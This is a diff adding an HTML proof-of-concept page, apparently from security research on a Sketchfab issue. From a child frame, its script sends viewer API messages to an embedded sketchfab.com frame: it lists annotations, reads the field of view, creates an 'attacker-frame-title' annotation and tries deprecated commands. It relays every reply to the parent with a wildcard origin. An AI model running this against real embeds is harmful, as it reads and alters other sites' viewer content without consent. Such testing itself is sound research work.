@@ -1,0 +1,64 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>i5734 sandbox child</title>
+<script>
+(function(){
+  var q = new URLSearchParams(location.search);
+  var t = parseInt(q.get('t'), 10);
+  var mode = q.get('mode') || 'versioned';
+  var iid = q.get('iid') || 'vuln1';
+  var nonce = q.get('n') || Math.random().toString(36).slice(2);
+  var created = false;
+  function log(o){ try{ parent.postMessage({relay:true, from:nonce, t:t, mode:mode, data:o}, '*'); }catch(e){} }
+  window.addEventListener('message', function(e){
+    if (e.origin !== 'https://sketchfab.com') return;
+    var d = e.data;
+    var summary;
+    try { summary = JSON.parse(JSON.stringify(d)); } catch(err) { summary = String(d); }
+    if (summary && summary.results && summary.results.length) {
+      summary = {type:summary.type, instanceId:summary.instanceId, requestId:summary.requestId,
+                 r0:summary.results[0], r1:summary.results[1],
+                 r2: Array.isArray(summary.results[2]) ? summary.results[2].length : summary.results[2],
+                 r2sample: Array.isArray(summary.results[2]) ? summary.results[2].slice(0,10) : undefined,
+                 json:(JSON.stringify(summary.results)||'').slice(0,600)};
+    }
+    if (summary && summary.requestId && String(summary.requestId).indexOf('create') === 0 && summary.type === 'api.request.result') created = true;
+    log({event:'child-got', origin:e.origin, data:summary});
+  });
+  log({event:'child-start', href:location.href, origin:String(window.origin), targetIndex:t, mode:mode, iid:iid});
+  var n = 0;
+  var iv = setInterval(function(){
+    n++;
+    if (n > 100) { clearInterval(iv); log({event:'child-done', ticks:n}); return; }
+    try {
+      var target = parent.frames[t];
+      if (!target) { log({event:'no-target', n:n}); return; }
+      if (mode === 'versioned') {
+        var k = n % 12;
+        if (k === 1) {
+          target.postMessage({type:'api.initialize', requestId:'init'+n, name:'1.12.1', instanceId:iid}, 'https://sketchfab.com');
+        }
+        if (k === 2 || k === 3) {
+          target.postMessage({type:'api.request', instanceId:iid, requestId:'list'+n, member:'getAnnotationList', arguments:[]}, 'https://sketchfab.com');
+        }
+        if (k === 5 && !created) {
+          target.postMessage({type:'api.request', instanceId:iid, requestId:'create'+n, member:'createAnnotationFromScenePosition', arguments:[[0,0,0],[0,-5,2],[0,0,0],'attacker-frame-title-'+nonce,'created from an unrelated origin']]}, 'https://sketchfab.com');
+        }
+        if (k === 6) {
+          target.postMessage({type:'api.request', instanceId:iid, requestId:'list2'+n, member:'getAnnotationList', arguments:[]}, 'https://sketchfab.com');
+        }
+        if (k === 7) {
+          target.postMessage({type:'api.request', instanceId:iid, requestId:'fov'+n, member:'getFov', arguments:[]}, 'https://sketchfab.com');
+        }
+      } else {
+        var kd = n % 8;
+        if (kd === 1 || kd === 2) {
+          target.postMessage({command:'lookat', eye:[0,8,8], target:[0,0,0], duration:0.1}, 'https://sketchfab.com');
+          target.postMessage({command:'answer', status:'probe', nonce:nonce, note:'deprecated-api-any-origin'}, 'https://sketchfab.com');
+        }
+      }
+    } catch(e) { log({event:'err', err:String(e), n:n}); }
+  }, 400);
+})();
+</script>
